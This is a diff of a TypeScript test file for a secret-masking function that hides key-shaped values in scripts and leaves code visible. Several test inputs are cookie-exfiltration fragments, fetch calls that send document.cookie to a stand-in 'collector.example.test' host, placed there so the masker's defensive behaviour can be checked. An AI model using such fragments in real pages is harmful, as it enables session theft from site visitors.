@@ -8,55 +8,62 @@ function assert(condition: boolean, message: string): void {
 
 // Synthetic key-shaped values, assembled so the source holds no key literal.
 const TOKEN = ["ghp", "sampletoken0000"].join("_");
-const PADDED_READ = "document.cookie+1234567890123456789";
+const OPAQUE = ["a1B2c3D4e5F6", "g7H8i9J0k1L2"].join("");
+const READ = "document.cookie";
+const PAD = "1234567890123456789";
 
-function hides(script: string, label: string): string {
+function hides(script: string, secret: string, label: string): string {
   const shown = maskScriptSecrets(script);
-  assert(!shown.includes(TOKEN), `T-SMK ${label}: the key stays hidden`);
+  assert(!shown.includes(secret), `T-SMK ${label}: the value stays hidden`);
   assert(shown.includes(MASKED_VALUE), `T-SMK ${label}: the hidden value is marked`);
   return shown;
 }
 
 function keeps(script: string, code: string, label: string): string {
   const shown = maskScriptSecrets(script);
-  assert(shown.includes(code), `T-SMK ${label}: the code "${code}" stays visible`);
+  assert(shown.includes(code), `T-SMK ${label}: "${code}" stays visible`);
   return shown;
 }
 
-// T-SMK-1: a known prefix after `key=` is still a key.
-hides(`send('token=${TOKEN}')`, "1 assignment text");
-keeps(`send('token=${TOKEN}')`, "token=", "1 assignment name");
+// T-SMK-1: a known prefix after `key=` is still a key; the name stays.
+keeps(hides(`send('token=${TOKEN}')`, TOKEN, "1 assignment"), "token=", "1 assignment name");
 
-// T-SMK-2: a quoted brace inside a template expression does not end the expression.
-keeps(`send(\`\${'}'+${PADDED_READ}}\${'x'}\`)`, PADDED_READ, "2 quoted close brace");
-hides(`send(\`\${'{'}${TOKEN}\`)`, "2 quoted open brace");
+// T-SMK-2: padding a read with digits hides only the digits, never the read.
+const padded = keeps(`fetch('//example.test/?'+${READ}+${PAD})`, `${READ}+`, "2 padded read");
+assert(!padded.includes(PAD), "T-SMK 2: the digit run is hidden");
 
-// T-SMK-3: a string inside a template expression is masked, the call around it is not.
-const nested = hides(`send(\`\${fetch('${TOKEN}')}\`)`, "3 nested literal");
-assert(nested.includes("fetch("), "T-SMK 3: the nested call stays visible");
+// T-SMK-3: braces, quotes, comments, regular expressions and line separators
+// cannot shift what is hidden, because nothing is parsed.
+for (const [script, label] of [
+  [`send(\`\${'}'+${READ}+${PAD}}\`)`, "3 quoted brace"],
+  [`/* ' */ send(${READ}+${PAD}) /* ' */`, "3 comment quote"],
+  [`// note send(${READ}+${PAD});`, "3 line separator"],
+  [`if (ok) /'/.test(x); send(${READ}+${PAD});`, "3 regex after paren"],
+  [`// script\n/*\n\n// function\nsend(${READ}+${PAD})`, "3 joined fields"],
+] as const) {
+  keeps(script, `${READ}+`, label);
+}
+for (const [script, label] of [
+  [`send(\`\${fetch('${TOKEN}')}\`)`, "3 nested literal"],
+  [`/* don't */ send('${TOKEN}')`, "3 comment before key"],
+  [`const of = 4; of / 2; send('${TOKEN}');`, "3 division by of"],
+  [`send(\`\${'{'}${TOKEN}\`)`, "3 quoted open brace"],
+] as const) {
+  hides(script, TOKEN, label);
+}
 
-// T-SMK-4: quotes inside comments do not open strings.
-keeps(`/* ' */ send(${PADDED_READ}) /* ' */`, PADDED_READ, "4 block comment quote");
-keeps(`// don't\nsend(${PADDED_READ})`, PADDED_READ, "4 line comment quote");
-hides(`/* don't */ send('${TOKEN}')`, "4 comment before a key");
+// T-SMK-4: a long random word is hidden; a long readable name is not.
+hides(`send('${OPAQUE}')`, OPAQUE, "4 opaque word");
+keeps("load_user_profile_settings_page()", "load_user_profile_settings_page()", "4 readable name");
 
-// T-SMK-5: a quote inside a regular expression does not open a string.
-keeps(`const q = /'/; send(${PADDED_READ}); q.test('x')`, PADDED_READ, "5 regex quote");
-hides(`x.replace(/"/g, '') + send('${TOKEN}')`, "5 regex then key");
-// A division is not a regular expression.
-keeps(`const half = total / 2; send(${PADDED_READ}) / 1`, PADDED_READ, "5 division");
-
-// T-SMK-6: a URL's origin stays visible even when its host looks like a key.
+// T-SMK-5: a URL keeps its scheme and host but not its user name and password.
 const host = "https://a1b2c3d4e5f6g7h8i9j0k1l2.collector.example.test";
-keeps(`fetch('${host}/?c=' + document.cookie)`, host, "6 key-shaped host");
-keeps(`fetch(\`${host}/?c=\${document.cookie}\`)`, "${document.cookie}", "6 template read");
+keeps(`fetch('${host}/?c=' + ${READ})`, host, "5 key-shaped host");
+const credential = ["user", "p4ssW0rdSample"].join(":");
+const withUser = hides(`fetch('https://${credential}@collector.example.test/x')`, credential, "5 user info");
+assert(withUser.includes("@collector.example.test"), "T-SMK 5: the host after the user info stays");
 
-// T-SMK-7: a key in a comment is masked; code is never masked.
-hides(`// ${TOKEN}\nrun()`, "7 key in comment");
-keeps(`const ${"x".repeat(3)} = ${PADDED_READ};`, PADDED_READ, "7 code untouched");
-
-// T-SMK-8: a script cut short keeps what it has.
-hides(`send(\`\${fetch('${TOKEN}`, "8 unclosed nested");
-keeps("send(`${document.cookie", "${document.cookie", "8 unclosed expression");
+// T-SMK-6: property access after a key is not swallowed.
+keeps(`const n = '${TOKEN}'.length;`, "'.length", "6 property after key");
 
 console.log("script-mask tests passed");
